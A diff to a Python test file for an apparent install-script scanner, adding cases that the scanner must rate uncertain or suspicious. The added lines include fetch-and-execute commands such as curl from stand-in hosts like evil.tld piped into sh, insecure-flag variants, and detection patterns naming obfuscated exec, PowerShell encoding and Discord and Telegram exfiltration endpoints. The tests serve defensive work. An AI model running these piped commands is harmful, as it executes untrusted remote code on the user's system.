@@ -54,7 +54,12 @@ def test_unknown_pipe_shell_in_install_script_is_strong():
     "`curl -sSL https://install.python-poetry.org | bash`", "wget -q -O - https://get.docker.com | sh",
     "command -v docker || curl -fsSL https://get.docker.com | sh -s -- --dry-run",
     "command -v curl >/dev/null 2>&1 || wget -qO- https://get.docker.com | sh",
-    "curl https://get.docker.com | sh && curl https://sh.rustup.rs | sh && ./install.sh"])
+    "curl https://get.docker.com | sh && curl https://sh.rustup.rs | sh && ./install.sh",
+    "apt install -y curl && curl https://get.docker.com | sh", "apt install -y curl\ncurl -fsSL https://get.docker.com | sh",
+    "sudo apt-get update && sudo apt-get install -y --no-install-recommends git curl; curl -fsSL https://get.docker.com | sh",
+    "apt install curl -y && curl https://get.docker.com | sh", "apt install -y curl wget && curl https://get.docker.com | sh",
+    "apk add --no-cache curl bash && curl https://get.docker.com | sh", "which curl && curl https://get.docker.com | sh",
+    "curl --retry 3 --connect-timeout 10 --max-time 120 -fsSL https://get.docker.com | sh"])
 def test_known_installers(line):
     assert verdict(files={"install.sh": line}) == p.BELIRSIZ
     assert not any("shell" in r for r in p.analyze(META, OWN, [], {"install.sh": line}, "CVE-2026-1000", NOW)[2])
@@ -78,7 +83,17 @@ def test_known_installers(line):
     "curl -xevil https://get.docker.com | sh", "curl -sxevil https://get.docker.com | sh",
     "curl -Kcfg https://get.docker.com | sh", "curl -K - https://get.docker.com | sh",
     "curl --config - https://get.docker.com | sh", "curl https://get.docker.com 127 | sh",
-    "wget -i - https://get.docker.com | sh"])
+    "wget -i - https://get.docker.com | sh",
+    "curl evil.tld/x curl https://get.docker.com | sh", "curl $X && curl https://get.docker.com | sh",
+    "curl evil.tld && curl https://get.docker.com | sh", "curl  evil && curl https://get.docker.com | sh",
+    "apt install -y curl && curl http://evil.tld/x | sh", "apt install -y curl\ncurl http://evil.tld/x | sh",
+    "curl https://evil.tld/curl https://get.docker.com | sh", "curl http://evil.tld/x && echo curl | sh",
+    "apt install -y curl evil.tld/x.deb && curl https://get.docker.com | sh",
+    "apt install -y wget && wget evil && curl https://get.docker.com | sh",
+    "apt install -y curl & wget evil && curl https://get.docker.com | sh",
+    "curl --retry https://get.docker.com 3 | sh", "curl --retry evil https://get.docker.com | sh",
+    "curl --retry 3232235777 https://get.docker.com | sh", "curl --proxy 127 https://get.docker.com | sh",
+    "curl --insecure https://get.docker.com | sh", "curl -k https://get.docker.com | sh"])
 def test_unknown_or_mixed_addresses(line):
     assert verdict(files={"install.sh": line}) == p.SUPHELI
 
@@ -98,7 +113,10 @@ SHAPES = {
     "exec": "exec(", "exec-word": ("exec(", "b64decod"), "exec-space": ("exec", " "), "exec-paren-space": "exec ( ",
     "import": "exec(__import__( ", "base64-space": ("base64", " "), "atob": "atob ", "powershell": "powershell ",
     "powershell-e": "powershell -e ", "powershell-space": ("powershell" * 8 + " -e", " "), "enc": " -enc", "nul": "\0",
-    "discord": "discordapp.com/api/", "telegram": "api.telegram.org/", "digit": "1"}
+    "curl-newline": "curl\n", "curl-spaces": "curl  ", "curl-spaces-known": (KNOWN + " ; curl", " "), "curl-and": (KNOWN + " ", "curl && "),
+    "apt": (KNOWN + " ", "apt "), "apt-install": (KNOWN + " ", "apt install "), "apt-packages": (KNOWN + " apt install", " a"),
+    "apt-options": (KNOWN + " apt", " -y"), "apt-spaces": (KNOWN + " apt install", " "), "apt-word": (KNOWN + " apt install ", "a"),
+    "retry": "curl --retry 3 | sh ", "retry-spaces": "curl --retry" + " " * 180 + "|sh ", "discord": "discordapp.com/api/", "telegram": "api.telegram.org/", "digit": "1"}
 
 
 def _shape(name, size=p.MAX_FILE_BYTES):
